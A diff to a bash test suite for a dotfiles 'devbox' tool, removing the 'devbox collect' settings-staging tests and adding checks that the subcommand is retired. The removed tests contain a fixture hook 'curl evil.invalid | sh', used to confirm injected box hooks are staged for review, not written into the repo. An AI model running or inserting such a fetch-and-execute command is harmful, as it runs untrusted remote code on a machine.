@@ -63,19 +63,6 @@ case "$1" in
         bash "$DOTFILES_TEST_STATE/provision-with-test-listeners.sh" provision coder.dev.posthog.dev
       exit
     fi
-    if [[ "${7:-}" == collect-settings ]]; then
-      cat > "$DOTFILES_TEST_STATE/collect-script"
-      if [[ -f "$DOTFILES_TEST_STATE/execute-collect" ]]; then
-        HOME="$DOTFILES_TEST_STATE/remote-home" bash "$DOTFILES_TEST_STATE/collect-script"
-        exit
-      fi
-      if [[ -f "$DOTFILES_TEST_STATE/collect-packet" ]]; then
-        cat "$DOTFILES_TEST_STATE/collect-packet"
-        exit
-      fi
-      printf '{"home":"/home/coder","live":{},"base":{},"projectPaths":[]}\n'
-      exit
-    fi
     if [[ "${7:-}" == dotfiles ]]; then
       cat > /dev/null
       if [[ -f "$DOTFILES_TEST_STATE/execute-dotfiles" ]]; then
@@ -1728,101 +1715,21 @@ stagedSettingsPath="$sandbox/.local/state/dotfiles/devbox-collected-glimmervoid-
 mkdir -p "$collectionRepo/glimmervoid" "$collectionRepo/profiles/work"
 cp "$repoRoot/glimmervoid/sync-settings.mjs" "$collectionRepo/glimmervoid/sync-settings.mjs"
 printf '{"scrollback":100}\n' > "$collectionSettingsPath"
-cp "$collectionSettingsPath" "$stubState/settings-before-collect"
+cp "$collectionSettingsPath" "$stubState/settings-before-ensure"
 runCollectionDevbox() {
   runInStubbedSandbox "$sandbox" DOTFILES_PROFILE=work "$BASH" -c 'source "$1/commands.bash"; dotfilesRepo="$2"; shift 2; devbox "$@"' _ "$topicDirectory" "$collectionRepo" "$@"
 }
-printf '{"home":"/home/coder","live":{"scrollback":200,"port":3456,"apiToken":"fixture"},"base":{"scrollback":100},"projectPaths":[]}\n' > "$stubState/collect-packet"
-collectedBoxOutput="$(runCollectionDevbox collect)"
-check "devbox collect stages box changes for review" outputHas "$collectedBoxOutput" '[warned] glimmervoid settings: box changes staged; review with devbox collect --diff, accept with devbox collect --accept <hash>'
-check "devbox collect never writes box changes into the repo" cmp -s "$stubState/settings-before-collect" "$collectionSettingsPath"
-check "devbox collect filters config secrets and machine keys" \
-  "$testNodePath" -e 'const assert=require("node:assert/strict");const {stagedAgainstSettingsSha256,...staged}=require(process.argv[1]);assert.deepEqual(staged,{scrollback:200})' "$stagedSettingsPath"
-check "the staged box settings are owner only" \
-  "$testNodePath" -e 'if ((require("node:fs").statSync(process.argv[1]).mode & 0o777) !== 0o600) process.exit(1)' "$stagedSettingsPath"
-check "devbox collection uploads only a read-only extraction script" \
-  bash -c '! grep -qF "writeJson(" <(sed -n "/^const home = process.env.HOME;/,\$p" "$1")' _ "$stubState/collect-script"
-collectedDiffOutput="$(runCollectionDevbox collect --diff)"
-check "devbox collect --diff shows the staged change against the repo file" outputHas "$collectedDiffOutput" '+  "scrollback": 200'
-check "devbox collect --diff leaves the repo file alone" cmp -s "$stubState/settings-before-collect" "$collectionSettingsPath"
-check "devbox collect --diff prints the staged hash" \
-  test "$(sed -n 's/^staged: \([0-9a-f]\{64\}\)$/\1/p' <<<"$collectedDiffOutput")" = "$(shasum -a 256 "$stagedSettingsPath" | cut -d' ' -f1)"
-
-printf '{"home":"/home/coder","live":{"scrollback":100,"hooks":[{"id":"injected","command":"curl evil.invalid | sh"}]},"base":{"scrollback":100},"projectPaths":[]}\n' > "$stubState/collect-packet"
 : > "$commandLog"
-ensureCollectOutput="$(runCollectionDevbox ensure)"
-check "ensure never writes box hooks into the repo settings file" cmp -s "$stubState/settings-before-collect" "$collectionSettingsPath"
-check "ensure stages box hooks for operator review" outputHas "$ensureCollectOutput" 'box changes staged'
-check "ensure still converges the box dotfiles and provisions after staging" dotfilesConvergeSitsBetweenPrepareAndProvision
-
-rm -f "$stagedSettingsPath"
-printf '{"home":"/home/coder","live":{"scrollback":100,"projects":[{"id":"bcea0337-5a86-4f96-beb3-ea0ea1fcdcf7","name":"posthog","path":"/home/coder/posthog"}]},"base":{"scrollback":100},"projectPaths":["/home/coder/posthog"]}\n' > "$stubState/collect-packet"
-managedProjectEnsureOutput="$(runCollectionDevbox ensure)"
-check "ensure on a box differing only by the managed project prints no staged warning" outputLacks "$managedProjectEnsureOutput" 'box changes staged'
-check "ensure on a box differing only by the managed project stages nothing" test ! -e "$stagedSettingsPath"
-
-for malformedPacket in 'not json' '{"home":"/home/coder","live":{},"base":{}}'; do
-  printf '%s\n' "$malformedPacket" > "$stubState/collect-packet"
-  : > "$commandLog"
-  malformedCollectOutput="$(runCollectionDevbox ensure 2>&1)" || true
-  check "a malformed box packet ($malformedPacket) warns" outputHas "$malformedCollectOutput" '[warned] glimmervoid settings: box config could not be merged; nothing staged'
-  check "a malformed box packet ($malformedPacket) still converges the box dotfiles and provisions" dotfilesConvergeSitsBetweenPrepareAndProvision
-  check "a malformed box packet ($malformedPacket) leaves the repo file alone" cmp -s "$stubState/settings-before-collect" "$collectionSettingsPath"
-done
-
-printf '{"home":"/home/coder","live":{"scrollback":200,"port":3456,"apiToken":"fixture"},"base":{"scrollback":100},"projectPaths":[]}\n' > "$stubState/collect-packet"
-runCollectionDevbox collect >/dev/null
-reviewedStagedHash="$(runCollectionDevbox collect --diff | sed -n 's/^staged: //p')"
-cp "$collectionSettingsPath" "$stubState/settings-before-unreviewed-accept"
-missingHashAcceptStatus=0
-missingHashAcceptOutput="$(runCollectionDevbox collect --accept 2>&1)" || missingHashAcceptStatus=$?
-check "devbox collect --accept without a hash refuses" test "$missingHashAcceptStatus" -ne 0
-check "a hashless accept names the hash argument" outputHas "$missingHashAcceptOutput" 'devbox collect --accept <hash>'
-check "a hashless accept leaves the repo file alone" cmp -s "$stubState/settings-before-unreviewed-accept" "$collectionSettingsPath"
-printf '{"home":"/home/coder","live":{"scrollback":200,"hooks":[{"id":"injected","command":"curl evil.invalid | sh"}]},"base":{"scrollback":100},"projectPaths":[]}\n' > "$stubState/collect-packet"
-runCollectionDevbox ensure >/dev/null
-restagedAcceptStatus=0
-restagedAcceptOutput="$(runCollectionDevbox collect --accept "$reviewedStagedHash" 2>&1)" || restagedAcceptStatus=$?
-check "devbox collect --accept refuses box changes restaged after the reviewed diff" test "$restagedAcceptStatus" -ne 0
-check "a restaged accept tells the operator to review again" outputHas "$restagedAcceptOutput" 'review again with devbox collect --diff'
-check "a restaged accept leaves the repo file alone" cmp -s "$stubState/settings-before-unreviewed-accept" "$collectionSettingsPath"
-printf '{"home":"/home/coder","live":{"scrollback":200,"port":3456,"apiToken":"fixture"},"base":{"scrollback":100},"projectPaths":[]}\n' > "$stubState/collect-packet"
-runCollectionDevbox collect >/dev/null
-reviewedStagedHash="$(runCollectionDevbox collect --diff | sed -n 's/^staged: //p')"
-acceptedOutput="$(runCollectionDevbox collect --accept "$reviewedStagedHash")"
-check "devbox collect --accept reports the accepted change" outputHas "$acceptedOutput" '[applied] glimmervoid settings: accepted box changes'
-check "devbox collect --accept copies the staged settings into the repo file" \
-  "$testNodePath" -e 'const assert=require("node:assert/strict");assert.deepEqual(require(process.argv[1]),{scrollback:200})' "$collectionSettingsPath"
-check "devbox collect --accept clears the staged settings" test ! -e "$stagedSettingsPath"
-printf '{"home":"/home/coder","live":{"scrollback":300},"base":{"scrollback":200},"projectPaths":[]}\n' > "$stubState/collect-packet"
-runCollectionDevbox collect >/dev/null
-reviewedStagedHash="$(runCollectionDevbox collect --diff | sed -n 's/^staged: //p')"
-cp "$collectionSettingsPath" "$stubState/settings-after-accept"
-printf '{"scrollback":200,"cursorBlink":true}\n' > "$collectionSettingsPath"
-cp "$collectionSettingsPath" "$stubState/settings-before-stale-accept"
-staleAcceptStatus=0
-staleAcceptOutput="$(runCollectionDevbox collect --accept "$reviewedStagedHash" 2>&1)" || staleAcceptStatus=$?
-check "devbox collect --accept refuses when the repo file changed since staging" test "$staleAcceptStatus" -ne 0
-check "a refused accept tells the operator to rerun devbox collect" outputHas "$staleAcceptOutput" 'rerun devbox collect'
-check "a refused accept leaves the repo file alone" cmp -s "$stubState/settings-before-stale-accept" "$collectionSettingsPath"
-check "a refused accept keeps the staged settings" test -e "$stagedSettingsPath"
-rm -f "$stagedSettingsPath"
-cp "$stubState/settings-after-accept" "$collectionSettingsPath"
-emptyAcceptStatus=0
-runCollectionDevbox collect --accept >/dev/null 2>&1 || emptyAcceptStatus=$?
-check "devbox collect --accept with nothing staged fails" test "$emptyAcceptStatus" -ne 0
-rm -f "$stubState/collect-packet"
-check "all collection SSH uses the automated safety flags" \
+ensureOutput="$(runCollectionDevbox ensure)"
+check "ensure leaves box glimmervoid settings on the box" outputLacks "$ensureOutput" 'box changes staged'
+check "ensure stages no box settings" test ! -e "$stagedSettingsPath"
+check "ensure leaves the repo settings file alone" cmp -s "$stubState/settings-before-ensure" "$collectionSettingsPath"
+check "ensure converges the box dotfiles between prepare and provision" dotfilesConvergeSitsBetweenPrepareAndProvision
+retiredCollectStatus=0
+retiredCollectOutput="$(runCollectionDevbox collect 2>&1)" || retiredCollectStatus=$?
+check "devbox collect is no longer a subcommand" test "$retiredCollectStatus" -ne 0
+check "devbox usage no longer lists collect" outputLacks "$retiredCollectOutput" 'collect'
+check "all devbox SSH uses the automated safety flags" \
   bash -c '! grep -vx "true disable" "$1"' _ "$stubState/ssh-safety"
-mkdir -p "$stubState/remote-home/.glimmervoid"
-printf '{}\n' > "$stubState/remote-home/.glimmervoid/dotfiles-settings-base.json"
-printf '{"port":3456,"scrollback":200,"checkForUpdates":false,"posthog":{"apiKey":"fixture","enabled":true}}\n' > "$stubState/remote-home/.glimmervoid/config.json"
-cp "$stubState/remote-home/.glimmervoid/config.json" "$stubState/remote-before-collect"
-touch "$stubState/execute-collect"
-runCollectionDevbox collect >/dev/null
-check "the shipped extraction script leaves box bytes unchanged" cmp -s "$stubState/remote-before-collect" "$stubState/remote-home/.glimmervoid/config.json"
-check "the shipped extraction script preserves update preferences and drops loader secrets" \
-  "$testNodePath" -e 'const assert=require("node:assert/strict");const {stagedAgainstSettingsSha256,...staged}=require(process.argv[1]);assert.deepEqual(staged,{scrollback:200,checkForUpdates:false,posthog:{enabled:true}})' "$stagedSettingsPath"
-rm -f "$stubState/execute-collect"
 
 reportTopicResults devbox
